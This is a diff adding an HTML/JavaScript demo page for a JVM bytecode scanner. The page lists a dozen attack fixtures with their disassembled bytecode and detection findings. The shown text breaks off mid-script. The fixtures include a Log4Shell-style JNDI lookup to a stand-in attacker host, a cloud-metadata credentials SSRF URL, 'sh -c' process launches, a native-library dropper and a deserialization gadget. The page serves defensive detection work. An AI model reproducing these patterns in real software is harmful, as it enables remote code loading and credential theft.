@@ -1,0 +1,488 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>ByteWarden JVM Lab — Interactive Bytecode Disassembler, -javaagent Neutralizer &amp; Gadget-Graph Studio</title>
+  <style>
+    :root {
+      --bg:#060a12; --panel:#0d1422; --panel2:#131d31; --border:#1e2d47;
+      --text:#e6edf7; --muted:#94a3b8; --cyan:#38bdf8; --green:#10b981; --amber:#f59e0b; --red:#f43f5e; --violet:#a78bfa;
+      --mono:"JetBrains Mono","SFMono-Regular",Consolas,monospace;
+      --sans:"Inter",-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    }
+    * { box-sizing:border-box; }
+    body { margin:0; background:var(--bg); color:var(--text); font-family:var(--sans); line-height:1.5; }
+    a { color:var(--cyan); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    .topbar { border-bottom:1px solid var(--border); background:#090f1c; padding:.9rem 1.5rem; display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:.8rem; }
+    .brand { font-family:var(--mono); font-weight:700; font-size:.95rem; color:var(--amber); }
+    .navlinks { display:flex; gap:1.1rem; font-family:var(--mono); font-size:.8rem; }
+    .wrap { max-width:1280px; margin:0 auto; padding:1.5rem 1.4rem 3.5rem; }
+    h1 { margin:.2rem 0 .35rem; font-size:1.65rem; letter-spacing:-.02em; }
+    .sub { color:var(--muted); font-size:.92rem; margin:0 0 1.35rem; max-width:940px; }
+    .layout { display:grid; grid-template-columns:360px 1fr; gap:1.2rem; align-items:start; }
+    @media (max-width: 960px) { .layout { grid-template-columns:1fr; } }
+    .card { background:var(--panel); border:1px solid var(--border); border-radius:12px; padding:1.1rem 1.2rem; margin-bottom:1rem; }
+    .card-title { font-family:var(--mono); font-size:.75rem; text-transform:uppercase; letter-spacing:.07em; color:var(--cyan); margin:0 0 .75rem; display:flex; justify-content:space-between; align-items:center; gap:.5rem; }
+    .presets { display:grid; gap:.45rem; max-height:580px; overflow-y:auto; padding-right:.2rem; }
+    .preset-btn { text-align:left; background:var(--panel2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:.55rem .7rem; cursor:pointer; font-size:.8rem; transition:border-color .15s, background .15s; }
+    .preset-btn:hover, .preset-btn.active { border-color:var(--cyan); background:#162440; }
+    .pid { font-family:var(--mono); font-size:.72rem; font-weight:700; margin-right:.4rem; }
+    .pid-atk { color:var(--red); }
+    .pid-cln { color:var(--green); }
+    .pdesc { display:block; color:var(--muted); font-size:.72rem; margin-top:.15rem; }
+    .verdict-bar { display:grid; grid-template-columns:repeat(auto-fit,minmax(160px,1fr)); gap:.75rem; margin-bottom:1rem; }
+    .vbox { background:#080e1a; border:1px solid var(--border); border-radius:10px; padding:.75rem .9rem; }
+    .vbox .k { font-family:var(--mono); font-size:.68rem; color:var(--muted); text-transform:uppercase; }
+    .vbox .v { font-family:var(--mono); font-size:1rem; font-weight:700; margin-top:.2rem; }
+    .v-block { color:var(--red); }
+    .v-allow { color:var(--green); }
+    .v-cyan { color:var(--cyan); }
+    .v-amber { color:var(--amber); }
+    .toggle-row { display:flex; flex-wrap:wrap; align-items:center; gap:.8rem; margin-bottom:1rem; background:#080e1a; border:1px solid var(--border); border-radius:10px; padding:.75rem 1rem; }
+    .btn { cursor:pointer; font-family:var(--mono); font-size:.79rem; padding:.5rem .9rem; border-radius:8px; border:1px solid rgba(56,189,248,.55); background:rgba(56,189,248,.16); color:var(--cyan); font-weight:700; }
+    .btn.patched { border-color:rgba(16,185,129,.65); background:rgba(16,185,129,.18); color:#6ee7b7; }
+    .btn:disabled { opacity:.45; cursor:not-allowed; }
+    .code-table { width:100%; border-collapse:collapse; font-family:var(--mono); font-size:.78rem; background:#05080f; border:1px solid #162238; border-radius:8px; overflow:hidden; }
+    .code-table th, .code-table td { padding:.42rem .65rem; border-bottom:1px solid #111b2e; text-align:left; }
+    .code-table th { color:var(--muted); font-size:.69rem; text-transform:uppercase; background:#080f1d; }
+    .row-danger { background:rgba(244,63,94,.12); }
+    .row-danger td { color:#fda4af; }
+    .row-patched { background:rgba(16,185,129,.11); }
+    .row-patched td { color:#6ee7b7; }
+    .hex-box { font-family:var(--mono); font-size:.77rem; background:#05080f; border:1px solid #162238; border-radius:8px; padding:.7rem .85rem; color:#93c5fd; word-break:break-all; line-height:1.7; }
+    .hex-tok { display:inline-block; padding:1px 5px; margin:2px; border-radius:4px; border:1px solid #223452; background:#0d192e; }
+    .hex-tok.bad { border-color:rgba(244,63,94,.6); background:rgba(244,63,94,.16); color:#fda4af; }
+    .hex-tok.good { border-color:rgba(16,185,129,.55); background:rgba(16,185,129,.14); color:#6ee7b7; }
+    .pill { display:inline-block; font-family:var(--mono); font-size:.71rem; padding:.2rem .55rem; border-radius:999px; font-weight:700; margin:.15rem .3rem .15rem 0; }
+    .pill-red { background:rgba(244,63,94,.16); border:1px solid rgba(244,63,94,.45); color:#fda4af; }
+    .pill-green { background:rgba(16,185,129,.15); border:1px solid rgba(16,185,129,.45); color:#6ee7b7; }
+    .pill-amber { background:rgba(245,158,11,.15); border:1px solid rgba(245,158,11,.45); color:#fcd34d; }
+  </style>
+</head>
+<body>
+  <header class="topbar">
+    <div class="brand">bytewarden-java // Interactive JVMS Bytecode &amp; -javaagent Lab</div>
+    <nav class="navlinks">
+      <a href="./index.html">Home</a>
+      <a href="./report.html">12-Attack Chaos Report</a>
+      <a href="https://github.com/jdishongh3/bytewarden-java">GitHub Repo</a>
+    </nav>
+  </header>
+
+  <main class="wrap">
+    <h1>JVMS §4 Disassembler, Gadget-Chain BFS Graph &amp; Live <code>-javaagent</code> Neutralizer</h1>
+    <p class="sub">
+      Explore all <strong>12 compiled JVM attack fixtures</strong> and <strong>4 benign enterprise classes</strong> from <code>ChaosSuite.java</code>. Inspect disassembled opcodes, operand-stack string tracking, interactive interprocedural call graphs, raw <code>0xACED</code> serialization wire frames, and toggle the zero-ASM <strong>11-byte <code>-Xverify:all</code> bytecode neutralizer</strong> live.
+    </p>
+
+    <div class="layout">
+      <aside>
+        <div class="card">
+          <div class="card-title"><span>JVM &amp; Wire Fixtures</span><span style="color:var(--muted)">12 ATK / 4 CLN</span></div>
+          <div class="presets" id="presetList"></div>
+        </div>
+      </aside>
+
+      <section>
+        <div class="verdict-bar">
+          <div class="vbox"><div class="k">Policy Verdict</div><div class="v" id="vVerdict">—</div></div>
+          <div class="vbox"><div class="k">Target Artifact</div><div class="v v-cyan" id="vTarget" style="font-size:.86rem">—</div></div>
+          <div class="vbox"><div class="k">Triggered Rule(s)</div><div class="v v-amber" id="vRules" style="font-size:.82rem">—</div></div>
+          <div class="vbox"><div class="k">Runtime State</div><div class="v v-cyan" id="vRuntime" style="font-size:.84rem">—</div></div>
+        </div>
+
+        <div class="toggle-row">
+          <button type="button" class="btn" id="patchToggleBtn">Apply Live -javaagent BytecodePatcher</button>
+          <span id="patchHint" style="font-family:var(--mono);font-size:.77rem;color:var(--muted)"></span>
+        </div>
+
+        <div class="card">
+          <div class="card-title"><span id="graphTitle">Interprocedural Call Graph / Wire Protocol Trace</span><span id="graphTag" style="color:var(--muted)"></span></div>
+          <svg id="graphSvg" viewBox="0 0 820 145" width="100%" height="145" style="background:#05080f;border:1px solid #162238;border-radius:8px;"></svg>
+        </div>
+
+        <div class="card">
+          <div class="card-title"><span id="disasmTitle">Disassembled JVMS Bytecode</span><span id="stackNote" style="color:var(--muted)"></span></div>
+          <div style="overflow-x:auto">
+            <table class="code-table" id="disasmTable"></table>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-title"><span id="hexTitle">Binary Bytecode / Wire Hex Inspector</span><span id="cpDelta" style="color:var(--muted)"></span></div>
+          <div class="hex-box" id="hexBox"></div>
+        </div>
+
+        <div class="card">
+          <div class="card-title"><span>Detected Findings &amp; SARIF 2.1.0 Evidence</span><span id="shaTag" style="color:var(--muted)"></span></div>
+          <div id="findingsBox"></div>
+        </div>
+      </section>
+    </div>
+  </main>
+
+  <script>
+  (function() {
+    const PATCHED_STUB_INSNS = (cls, method, rule) => [
+      { pc:0, hex:'BB 00 1A', op:'new', arg:'java/lang/SecurityException', patched:true },
+      { pc:3, hex:'59', op:'dup', arg:'', patched:true },
+      { pc:4, hex:'13 00 20', op:'ldc_w', arg:'"ByteWarden blocked unauthorized JVM sink in ' + cls + '.' + method + ' (' + rule + ')"', patched:true },
+      { pc:7, hex:'B7 00 1E', op:'invokespecial', arg:'java/lang/SecurityException.<init>(Ljava/lang/String;)V', patched:true },
+      { pc:10, hex:'BF', op:'athrow', arg:'/* 0 branches => 0 StackMapTable frames; -Xverify:all CLEAN */', patched:true },
+    ];
+
+    const FIXTURES = [
+      {
+        id:'JVM-01', atk:true, patchable:true, name:'Direct Runtime.exec() Backdoor',
+        target:'sandbox/Atk01RuntimeExec.run()V', rules:'BW-EXEC-01', sha:'08e94b9dba2e35de',
+        stack:'stack_consts=["id"]', graphTag:'Direct Sink Invocation',
+        nodes:['sandbox/Atk01RuntimeExec.run()', 'java/lang/Runtime.getRuntime()', 'java/lang/Runtime.exec("id")'],
+        insns:[
+          { pc:0, hex:'B8 00 0B', op:'invokestatic', arg:'java/lang/Runtime.getRuntime()Ljava/lang/Runtime;' },
+          { pc:3, hex:'13 00 0D', op:'ldc_w', arg:'"id"' },
+          { pc:6, hex:'B6 00 10', op:'invokevirtual', arg:'java/lang/Runtime.exec(Ljava/lang/String;)Ljava/lang/Process;', bad:true },
+          { pc:9, hex:'57', op:'pop', arg:'' },
+          { pc:10, hex:'B1', op:'return', arg:'' },
+        ],
+        finding:'BW-EXEC-01 CRITICAL: sandbox/Atk01RuntimeExec.run()V @pc=6 -> java/lang/Runtime.exec(String) [stack_consts=["id"]]'
+      },
+      {
+        id:'JVM-02', atk:true, patchable:true, name:'ProcessBuilder Shell Injection',
+        target:'sandbox/Atk02ProcessBuilder.run()V', rules:'BW-EXEC-01', sha:'dcaca749248e7d4a',
+        stack:'stack_consts=["sh", "-c"]', graphTag:'Array Argument + Sink',
+        nodes:['sandbox/Atk02ProcessBuilder.run()', 'new ProcessBuilder(["sh","-c"])', 'ProcessBuilder.start()'],
+        insns:[
+          { pc:0, hex:'BB 00 07', op:'new', arg:'java/lang/ProcessBuilder' },
+          { pc:3, hex:'59', op:'dup', arg:'' },
+          { pc:4, hex:'05 BD 00 09', op:'anewarray', arg:'java/lang/String (len=2)' },
+          { pc:10, hex:'13 00 0B', op:'ldc_w', arg:'"sh"' },
+          { pc:16, hex:'13 00 0D', op:'ldc_w', arg:'"-c"' },
+          { pc:20, hex:'B7 00 10', op:'invokespecial', arg:'java/lang/ProcessBuilder.<init>([Ljava/lang/String;)V', bad:true },
+          { pc:23, hex:'B6 00 13', op:'invokevirtual', arg:'java/lang/ProcessBuilder.start()Ljava/lang/Process;', bad:true },
+          { pc:26, hex:'57 B1', op:'return', arg:'' },
+        ],
+        finding:'BW-EXEC-01 CRITICAL: ProcessBuilder.<init> & start() with shell tokens ["sh", "-c"]'
+      },
+      {
+        id:'JVM-03', atk:true, patchable:true, name:'Reflective Class.forName + Method.invoke',
+        target:'sandbox/Atk03ReflectiveExec.run()V', rules:'BW-REFL-01, BW-REFL-02', sha:'0c790085c060a064',
+        stack:'Reflectively resolves java.lang.Runtime', graphTag:'Operand-Stack Dataflow',
+        nodes:['sandbox/Atk03ReflectiveExec.run()', 'Class.forName("java.lang.Runtime")', 'Method.invoke(...)'],
+        insns:[
+          { pc:0, hex:'13 00 08', op:'ldc_w', arg:'"java.lang.Runtime"' },
+          { pc:3, hex:'B8 00 0C', op:'invokestatic', arg:'java/lang/Class.forName(Ljava/lang/String;)Ljava/lang/Class;', bad:true },
+          { pc:6, hex:'57 01 01 01', op:'aconst_null x3', arg:'(Method, target, args)' },
+          { pc:10, hex:'B6 00 10', op:'invokevirtual', arg:'java/lang/reflect/Method.invoke(...)Ljava/lang/Object;', bad:true },
+          { pc:13, hex:'57 B1', op:'return', arg:'' },
+        ],
+        finding:'BW-REFL-02 + BW-REFL-01: Operand stack tracks "java.lang.Runtime" directly into Class.forName() + Method.invoke()'
+      },
+      {
+        id:'JVM-04', atk:true, patchable:true, name:'3-Hop Serializable readObject() Gadget Chain',
+        target:'sandbox/GadgetEntry -> Trampoline -> Sink', rules:'BW-EXEC-01, BW-GADGET-CHAIN', sha:'a408928f6886ca6d',
+        stack:'BFS Exact 4-Node Witness Path', graphTag:'Interprocedural BFS Gadget Chain',
+        nodes:['GadgetEntry.readObject()', 'GadgetTrampoline.bridge()', 'GadgetSink.execute()', 'Runtime.exec("whoami")'],
+        insns:[
+          { pc:0, hex:'B8 00 0B', op:'invokestatic', arg:'sandbox/GadgetTrampoline.bridge()V  [Hop 1 in GadgetEntry.readObject]' },
+          { pc:0, hex:'B8 00 0B', op:'invokestatic', arg:'sandbox/GadgetSink.execute()V  [Hop 2 in GadgetTrampoline.bridge]' },
+          { pc:0, hex:'B8 00 0B', op:'invokestatic', arg:'java/lang/Runtime.getRuntime()Ljava/lang/Runtime;' },
+          { pc:3, hex:'13 00 0D', op:'ldc_w', arg:'"whoami"' },
+          { pc:6, hex:'B6 00 10', op:'invokevirtual', arg:'java/lang/Runtime.exec(Ljava/lang/String;)Ljava/lang/Process;  [Terminal Sink]', bad:true },
+        ],
+        finding:'BW-GADGET-CHAIN CRITICAL: GadgetEntry#readObject -> GadgetTrampoline#bridge -> GadgetSink#execute -> java/lang/Runtime.exec'
+      },
+      {
+        id:'JVM-05', atk:true, patchable:true, name:'JNDI / Log4Shell LDAP Lookup Injection',
+        target:'sandbox/Atk05JndiLookup.run()V', rules:'BW-JNDI-01', sha:'c8aaad6fd0978cab',
+        stack:'stack_consts=["ldap://attacker.invalid:1389/Exploit"]', graphTag:'JNDI Remote Lookup',
+        nodes:['sandbox/Atk05JndiLookup.run()', 'new InitialContext()', 'lookup("ldap://attacker.invalid:1389/Exploit")'],
+        insns:[
+          { pc:0, hex:'BB 00 07', op:'new', arg:'javax/naming/InitialContext' },
+          { pc:3, hex:'59 B7 00 0B', op:'invokespecial', arg:'javax/naming/InitialContext.<init>()V' },
+          { pc:7, hex:'13 00 0D', op:'ldc_w', arg:'"ldap://attacker.invalid:1389/Exploit"' },
+          { pc:10, hex:'B6 00 10', op:'invokevirtual', arg:'javax/naming/InitialContext.lookup(Ljava/lang/String;)Ljava/lang/Object;', bad:true },
+          { pc:13, hex:'57 B1', op:'return', arg:'' },
+        ],
+        finding:'BW-JNDI-01 CRITICAL: Remote LDAP classloading vector in InitialContext.lookup()'
+      },
+      {
+        id:'JVM-06', atk:true, patchable:true, name:'sun.misc.Unsafe Raw Memory Escape',
+        target:'sandbox/Atk06UnsafeEscape.run()V', rules:'BW-UNSAFE-01', sha:'92398c564a47d58c',
+        stack:'Direct sun/misc/Unsafe reference', graphTag:'Raw Off-Heap Escape',
+        nodes:['sandbox/Atk06UnsafeEscape.run()', 'sun/misc/Unsafe.getUnsafe()'],
+        insns:[
+          { pc:0, hex:'B8 00 0B', op:'invokestatic', arg:'sun/misc/Unsafe.getUnsafe()Lsun/misc/Unsafe;', bad:true },
+          { pc:3, hex:'57', op:'pop', arg:'' },
+          { pc:4, hex:'B1', op:'return', arg:'' },
+        ],
+        finding:'BW-UNSAFE-01 CRITICAL: Unauthorized access to sun/misc/Unsafe bypassing JVM memory safety'
+      },
+      {
+        id:'JVM-07', atk:true, patchable:true, name:'Dynamic ClassLoader.defineClass() Dropper',
+        target:'sandbox/Atk07RogueLoader.loadRogue([B)', rules:'BW-LOADER-01', sha:'99c97869f48d7201',
+        stack:'Extends java/lang/ClassLoader', graphTag:'Fileless In-Memory Dropper',
+        nodes:['sandbox/Atk07RogueLoader.loadRogue([B)', 'ClassLoader.defineClass(byte[])'],
+        insns:[
+          { pc:0, hex:'2A 01 2B 03 03', op:'aload_0..iconst_0', arg:'(this, null, bytecode[], 0, 0)' },
+          { pc:5, hex:'B6 00 0B', op:'invokevirtual', arg:'java/lang/ClassLoader.defineClass(String,[B,int,int)Class', bad:true },
+          { pc:8, hex:'B0', op:'areturn', arg:'' },
+        ],
+        finding:'BW-LOADER-01 CRITICAL: Fileless in-memory class injection via ClassLoader.defineClass()'
+      },
+      {
+        id:'JVM-08', atk:true, patchable:true, name:'Cloud-Metadata IMDS SSRF (169.254.169.254)',
+        target:'sandbox/Atk08CloudSsrf.run()V', rules:'BW-SSRF-01', sha:'e23d3eb88ea981ae',
+        stack:'AWS IMDS URL on operand stack', graphTag:'Cloud Metadata SSRF',
+        nodes:['sandbox/Atk08CloudSsrf.run()', 'ldc "http://169.254.169.254/..."', 'java/net/URL.<init>(String)'],
+        insns:[
+          { pc:0, hex:'BB 00 07', op:'new', arg:'java/net/URL' },
+          { pc:3, hex:'59', op:'dup', arg:'' },
+          { pc:4, hex:'13 00 09', op:'ldc_w', arg:'"http://169.254.169.254/latest/meta-data/iam/security-credentials/"' },
+          { pc:7, hex:'B7 00 0C', op:'invokespecial', arg:'java/net/URL.<init>(Ljava/lang/String;)V', bad:true },
+          { pc:10, hex:'57 B1', op:'return', arg:'' },
+        ],
+        finding:'BW-SSRF-01 CRITICAL: Operand stack detects AWS IMDS 169.254.169.254 flowing into java/net/URL.<init>'
+      },
+      {
+        id:'JVM-09', atk:true, patchable:true, name:'Stealth <clinit> Static Initializer Backdoor',
+        target:'sandbox/Atk09ClinitDropper.<clinit>()V', rules:'BW-CLINIT-01, BW-JNI-01', sha:'980fcf9471b53ac1',
+        stack:'stack_consts=["evil_rootkit"]', graphTag:'Stealth Class-Init Trigger',
+        nodes:['Class.forName(Atk09ClinitDropper)', '<clinit>() auto-exec', 'System.loadLibrary("evil_rootkit")'],
+        insns:[
+          { pc:0, hex:'13 00 07', op:'ldc_w', arg:'"evil_rootkit"' },
+          { pc:3, hex:'B8 00 0B', op:'invokestatic', arg:'java/lang/System.loadLibrary(Ljava/lang/String;)V', bad:true },
+          { pc:6, hex:'B1', op:'return', arg:'' },
+        ],
+        finding:'BW-CLINIT-01 + BW-JNI-01 CRITICAL: Fires automatically during JVM class initialization; neutralized before native library loads!'
+      },
+      {
+        id:'JVM-10', atk:true, patchable:true, name:'InvokeDynamic BootstrapMethods Indirection',
+        target:'sandbox/Atk10IndyHide.run()V', rules:'BW-EXEC-01, BW-INDY-01', sha:'caf578766876578e',
+        stack:'Resolved via BootstrapMethods #0', graphTag:'InvokeDynamic MethodHandle Resolution',
+        nodes:['sandbox/Atk10IndyHide.run()', 'invokedynamic #bsm0', 'MethodHandle(REF_invokeVirtual)', 'Runtime.exec(String)'],
+        insns:[
+          { pc:0, hex:'BA 00 12 00 00', op:'invokedynamic', arg:'apply()Function [bsm#0 -> java/lang/Runtime.exec(String)]', bad:true },
+          { pc:5, hex:'57', op:'pop', arg:'' },
+          { pc:6, hex:'B1', op:'return', arg:'' },
+        ],
+        finding:'BW-INDY-01 + BW-EXEC-01 CRITICAL: Parses BootstrapMethods attribute & MethodHandle target to unmask obfuscated Runtime.exec'
+      },
+      {
+        id:'JVM-11', atk:true, patchable:false, wire:true, name:'0xACED Wire Serialization Gadget + Proxy',
+        target:'Raw Java Serialization Wire Stream (0xACED0005)', rules:'BW-WIRE-PROXY, BW-WIRE-GADGET', sha:'b997003a2c1ab556',
+        stack:'Blocked BEFORE ObjectInputStream runs', graphTag:'0xACED Binary Wire Inspection',
+        nodes:['0xAC 0xED 0x00 0x05', '0x7D TC_PROXYCLASSDESC', '0x72 InvokerTransformer', 'WIRE BLOCKED'],
+        wireTokens:[
+          { hex:'AC ED 00 05', lbl:'STREAM_MAGIC v5', kind:'good' },
+          { hex:'73', lbl:'TC_OBJECT (depth=1)', kind:'norm' },
+          { hex:'7D 00 00 00 01 ...', lbl:'TC_PROXYCLASSDESC (java.util.Map)', kind:'bad' },
+          { hex:'73 72 00 38', lbl:'TC_CLASSDESC (len=56)', kind:'bad' },
+          { hex:'org.apache.commons.collections.functors.InvokerTransformer', lbl:'KNOWN GADGET', kind:'bad' },
+        ],
+        finding:'BW-WIRE-PROXY + BW-WIRE-GADGET CRITICAL: Intercepted raw 0xACED stream before ObjectInputStream instantiated any class!'
+      },
+      {
+        id:'JVM-12', atk:true, patchable:false, wire:true, name:'0xACED 100M Array + Depth-36 DoS Bomb',
+        target:'Raw Java Serialization Wire Stream (0xACED0005)', rules:'BW-WIRE-ARRAY-BOMB, BW-WIRE-DEPTH', sha:'a58b8a7168a4fdab',
+        stack:'Blocked in <20 us with 0 heap allocation', graphTag:'0xACED Pre-Allocation DoS Defense',
+        nodes:['0xAC 0xED 0x00 0x05', '0x75 TC_ARRAY (100,000,000)', '36x TC_OBJECT (depth>24)', 'WIRE BLOCKED'],
+        wireTokens:[
+          { hex:'AC ED 00 05', lbl:'STREAM_MAGIC v5', kind:'good' },
+          { hex:'75 71 00 7E 00 00', lbl:'TC_ARRAY + TC_REFERENCE', kind:'bad' },
+          { hex:'05 F5 E1 00', lbl:'arrayLength = 100,000,000 (OOM BOMB)', kind:'bad' },
+          { hex:'73 73 73 ... (x36)', lbl:'36x TC_OBJECT (exceeds maxDepth=24)', kind:'bad' },
+        ],
+        finding:'BW-WIRE-ARRAY-BOMB + BW-WIRE-DEPTH CRITICAL: Stopped 100M-element OOM + nested graph bomb before allocation'
+      },
+      {
+        id:'CLN-01', atk:false, patchable:false, name:'Pure Numeric Ledger Calculator',
+        target:'sandbox/Clean01Math.compute()I', rules:'NONE', sha:'91b5366dbbdea734',
+        stack:'Zero dangerous sinks (returns 42)', graphTag:'Clean Bytecode — Native JIT',
+        nodes:['sandbox/Clean01Math.compute()', 'bipush 42', 'ireturn 42 (ALLOW)'],
+        insns:[
+          { pc:0, hex:'10 2A', op:'bipush', arg:'42' },
+          { pc:2, hex:'AC', op:'ireturn', arg:'' },
+        ],
+        finding:'CLEAN ALLOW (0% FP): Verified untouched execution returning 42 under live -javaagent.'
+      },
+      {
+        id:'CLN-02', atk:false, patchable:false, name:'Clean Serializable Invoice DTO',
+        target:'sandbox/Clean02InvoiceDto.status()', rules:'NONE', sha:'d0cab43af5a38b4f',
+        stack:'Serializable with 0 gadget hops', graphTag:'Clean Serializable POJO',
+        nodes:['sandbox/Clean02InvoiceDto.status()', 'ldc "INVOICE_VERIFIED_2026"', 'areturn (ALLOW)'],
+        insns:[
+          { pc:0, hex:'13 00 08', op:'ldc_w', arg:'"INVOICE_VERIFIED_2026"' },
+          { pc:3, hex:'B0', op:'areturn', arg:'' },
+        ],
+        finding:'CLEAN ALLOW (0% FP): Serializable interface present with zero reachable sinks.'
+      },
+      {
+        id:'CLN-03', atk:false, patchable:false, name:'Cryptographic SHA-256 Utility Class',
+        target:'sandbox/Clean03Digest.digest()', rules:'NONE', sha:'2da9253cae8d10ad',
+        stack:'Standard JDK MessageDigest API', graphTag:'Clean JDK Crypto Helper',
+        nodes:['sandbox/Clean03Digest.digest()', 'MessageDigest.getInstance("SHA-256")', 'areturn (ALLOW)'],
+        insns:[
+          { pc:0, hex:'13 00 08', op:'ldc_w', arg:'"SHA-256"' },
+          { pc:3, hex:'B8 00 0C', op:'invokestatic', arg:'java/security/MessageDigest.getInstance(String)MessageDigest' },
+          { pc:6, hex:'B0', op:'areturn', arg:'' },
+        ],
+        finding:'CLEAN ALLOW (0% FP): Standard cryptographic utility executes at native JIT speed.'
+      },
+      {
+        id:'CLN-04', atk:false, patchable:false, name:'Clean HTTPS Public API Client',
+        target:'sandbox/Clean04PublicUri.endpoint()', rules:'NONE', sha:'50ec89b6485b1600',
+        stack:'Public HTTPS endpoint + clean 0xACED stream', graphTag:'Public HTTPS — Non-IMDS',
+        nodes:['sandbox/Clean04PublicUri.endpoint()', 'URI.create("https://api.enterprise.example/v2/invoices")', 'areturn (ALLOW)'],
+        insns:[
+          { pc:0, hex:'13 00 08', op:'ldc_w', arg:'"https://api.enterprise.example/v2/invoices"' },
+          { pc:3, hex:'B8 00 0C', op:'invokestatic', arg:'java/net/URI.create(Ljava/lang/String;)Ljava/net/URI;' },
+          { pc:6, hex:'B0', op:'areturn', arg:'' },
+        ],
+        finding:'CLEAN ALLOW (0% FP): Public HTTPS URL + clean io.bytewarden.safe.InvoiceRecord wire payload allowed.'
+      },
+    ];
+
+    let activeIdx = 3; // Default to JVM-04 (3-Hop Serializable Gadget Chain) for instant wow factor!
+    let patchApplied = false;
+
+    function esc(s) {
+      return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+    }
+
+    function renderGraph(fx, isPatched) {
+      const svg = document.getElementById('graphSvg');
+      const nodes = isPatched
+        ? [fx.nodes[0], 'ByteWardenAgent ClassFileTransformer', 'throw new SecurityException(...)']
+        : fx.nodes;
+      const n = nodes.length;
+      const W = 820, pad = 26;
+      const boxW = Math.min(188, Math.floor((W - pad * 2 - (n - 1) * 34) / n));
+      const step = boxW + 34;
+      const startX = Math.floor((W - (n * boxW + (n - 1) * 34)) / 2);
+      let html = '<defs><marker id="arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M 0 1 L 10 5 L 0 9 z" fill="#64748b"/></marker></defs>';
+
+      for (let i = 0; i < n; i++) {
+        const x = startX + i * step;
+        const y = 44;
+        const isLast = (i === n - 1);
+        const stroke = isPatched ? (isLast ? '#10b981' : '#38bdf8')
+          : (fx.atk ? (isLast ? '#f43f5e' : (i === 0 ? '#f59e0b' : '#38bdf8')) : '#10b981');
+        const fill = isPatched && isLast ? 'rgba(16,185,129,0.16)'
+          : (fx.atk && isLast ? 'rgba(244,63,94,0.16)' : '#0b1322');
+        const lbl = nodes[i].length > 26 ? nodes[i].slice(0, 24) + '…' : nodes[i];
+        const sub = isPatched ? (i === 0 ? 'CLASS LOAD' : (i === 1 ? '-javaagent' : 'CONTAINED'))
+          : (fx.atk ? (i === 0 ? 'ENTRY' : (isLast ? 'SINK / BLOCK' : 'HOP ' + i)) : 'CLEAN');
+
+        if (i < n - 1) {
+          html += `<line x1="${x + boxW}" y1="${y + 28}" x2="${x + step - 4}" y2="${y + 28}" stroke="#64748b" stroke-width="1.8" marker-end="url(#arr)"/>`;
+        }
+        html += `<rect x="${x}" y="${y}" width="${boxW}" height="56" rx="8" fill="${fill}" stroke="${stroke}" stroke-width="1.5"/>`;
+        html += `<text x="${x + boxW/2}" y="${y + 20}" text-anchor="middle" fill="${stroke}" font-family="monospace" font-size="9.5" font-weight="700">${esc(sub)}</text>`;
+        html += `<text x="${x + boxW/2}" y="${y + 39}" text-anchor="middle" fill="#e2e8f0" font-family="monospace" font-size="10">${esc(lbl)}</text>`;
+      }
+      svg.innerHTML = html;
+    }
+
+    function renderActive() {
+      const fx = FIXTURES[activeIdx];
+      const showPatched = patchApplied && fx.patchable;
+
+      document.getElementById('vTarget').textContent = fx.target;
+      document.getElementById('vRules').textContent = fx.rules;
+      document.getElementById('shaTag').textContent = 'sha256: ' + fx.sha + '…';
+      document.getElementById('graphTag').textContent = showPatched ? 'LIVE -javaagent NEUTRALIZED' : fx.graphTag;
+      document.getElementById('stackNote').textContent = showPatched ? 'max_stack=3, 0 branches, -Xverify:all CLEAN' : fx.stack;
+
+      const vEl = document.getElementById('vVerdict');
+      if (!fx.atk) {
+        vEl.textContent = 'ALLOW (CLEAN)';
+        vEl.className = 'v v-allow';
+        document.getElementById('vRuntime').textContent = 'Native JIT Exec';
+      } else if (showPatched) {
+        vEl.textContent = 'NEUTRALIZED';
+        vEl.className = 'v v-allow';
+        document.getElementById('vRuntime').textContent = 'Throws SecurityException';
+      } else {
+        vEl.textContent = 'BLOCK (CRITICAL)';
+        vEl.className = 'v v-block';
+        document.getElementById('vRuntime').textContent = fx.wire ? 'Blocked on 0xACED Wire' : 'Quarantined at Load';
+      }
+
+      const btn = document.getElementById('patchToggleBtn');
+      btn.disabled = !fx.patchable;
+      btn.className = 'btn' + (showPatched ? ' patched' : '');
+      btn.textContent = showPatched
+        ? 'Revert to Original Malicious Bytecode'
+        : 'Apply Live -javaagent BytecodePatcher';
+      document.getElementById('patchHint').textContent = fx.patchable
+        ? (showPatched ? 'Binary JVMS Code attribute replaced with 11-byte SecurityException throw stub (+8 CP entries).' : 'Click to rewrite binary Code attribute without ASM/ByteBuddy.')
+        : (fx.wire ? 'Intercepted pre-instantiation at raw 0xACED wire layer.' : 'Benign class runs untouched at native JIT speed.');
+
+      renderGraph(fx, showPatched);
+
+      // Disassembly or Wire table
+      const tbl = document.getElementById('disasmTable');
+      const hexBox = document.getElementById('hexBox');
+      if (fx.wire) {
+        document.getElementById('disasmTitle').textContent = '0xACED Java Serialization Wire Protocol Token Trace';
+        document.getElementById('hexTitle').textContent = 'Raw 0xACED Binary Wire Stream Tokens';
+        document.getElementById('cpDelta').textContent = 'Pre-ObjectInputStream Scanner';
+        tbl.innerHTML = '<thead><tr><th>Token</th><th>Raw Hex / Payload</th><th>Firewall Classification</th></tr></thead><tbody>'
+          + fx.wireTokens.map((t, i) => `<tr class="${t.kind==='bad'?'row-danger':''}"><td>#${i}</td><td>${esc(t.hex)}</td><td>${esc(t.lbl)}</td></tr>`).join('')
+          + '</tbody>';
+        hexBox.innerHTML = fx.wireTokens.map(t => `<span class="hex-tok ${t.kind==='bad'?'bad':(t.kind==='good'?'good':'')}">${esc(t.hex)}</span>`).join(' ');
+      } else {
+        document.getElementById('disasmTitle').textContent = showPatched
+          ? 'Patched JVMS Bytecode (11-Byte -Xverify:all Throw Stub)'
+          : 'Disassembled JVMS §6 Bytecode (Original Method)';
+        document.getElementById('hexTitle').textContent = showPatched
+          ? 'Patched Binary Code Attribute Hex (11 Bytes)'
+          : 'Original Binary Code Attribute Hex';
